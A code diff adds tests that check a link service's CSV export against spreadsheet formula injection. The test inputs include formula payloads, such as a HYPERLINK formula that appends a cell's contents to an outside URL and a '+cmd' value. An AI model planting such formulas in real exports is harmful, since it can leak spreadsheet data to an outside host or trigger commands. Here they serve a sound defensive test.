@@ -1,6 +1,6 @@
 import { expect, it } from "vitest"
 import { AnalyticsService } from "./analytics-service"
-import { parseCsv, toCsv } from "./csv"
+import { parseCsv, toCsv, unescapeFormula } from "./csv"
 import { linksToCsv, parseLinksCsv } from "./links-csv"
 import { readUtm, writeUtm } from "./redirect-url"
 import { resetDatabase } from "./test-postgres"
@@ -11,6 +11,40 @@ it("round-trips quotes, separators and line breaks", () => {
   const row = ['say "hi"', "a,b;c", "two\r\nlines", ""]
   expect(parseCsv(toCsv(["a", "b", "c", "d"], [row]))[1].cells).toEqual(row)
   expect(() => parseCsv('a,b\n"open')).toThrow(/quote/)
+})
+
+it("exports text that looks like a formula as text, and reads it back", () => {
+  const values = [
+    '=HYPERLINK("https://example.org/?"&A1)',
+    "=1+1",
+    "+cmd",
+    "@x",
+    "-",
+    "-alias",
+    "-alias|_x",
+    "\t=1",
+    "\r=1",
+    "'=kept",
+    "''=kept",
+    "'90s",
+    "it's",
+    "plain",
+  ]
+  const [, ...rows] = parseCsv(
+    toCsv(
+      ["text"],
+      values.map((value) => [value])
+    )
+  )
+  const cells = rows.map((row) => row.cells[0])
+  for (const cell of cells) expect(cell).not.toMatch(/^[=+\-@\t\r]/)
+  expect(cells.map(unescapeFormula)).toEqual(values)
+  expect(cells.slice(-3)).toEqual(["'90s", "it's", "plain"])
+
+  const date = new Date("2026-01-02T03:04:05Z")
+  expect(toCsv(["a", "b", "c", "d"], [[-5, true, date, null]])).toBe(
+    "\uFEFFa,b,c,d\r\n-5,true,2026-01-02T03:04:05.000Z,\r\n"
+  )
 })
 
 it("reads Excel files with semicolons and reports the line of each error", () => {
@@ -86,6 +120,36 @@ it("exports links that can be imported again, and flat analytics", async () => {
       await analytics.getAnalytics("main", new Date("2026-05-11T00:00:00Z"))
     )?.scopes.map((scope) => scope.key)
   ).toContain("source:qr")
+})
+
+it("round-trips links whose texts look like formulas", async () => {
+  const service = new UrlService({ pool: await resetDatabase() })
+  const settings = { og_title: "'=kept", og_description: "@SUM(1+1)" }
+  await service.createShortUrl(
+    "https://example.org/",
+    "-code",
+    ["-alias", "_x"],
+    ["+cmd", "=1+1"],
+    false,
+    settings
+  )
+  const csv = linksToCsv(await service.getLinksForExport(), "example.org")
+  for (const cell of parseCsv(csv)[1].cells)
+    expect(cell).not.toMatch(/^[=+\-@\t\r]/)
+  const [row] = parseLinksCsv(csv)
+  expect(row).toMatchObject({
+    input: {
+      shortCode: "-code",
+      aliases: ["-alias", "_x"],
+      tags: expect.arrayContaining(["+cmd", "=1+1"]),
+      ...settings,
+    },
+  })
+
+  // Exports never hold a password, so a written one is taken as it is.
+  expect(
+    parseLinksCsv("url,password\nhttps://example.org,'=secret")
+  ).toMatchObject([{ input: { password: "'=secret" } }])
 })
 
 it("does not import protected or used-up links as open ones", async () => {
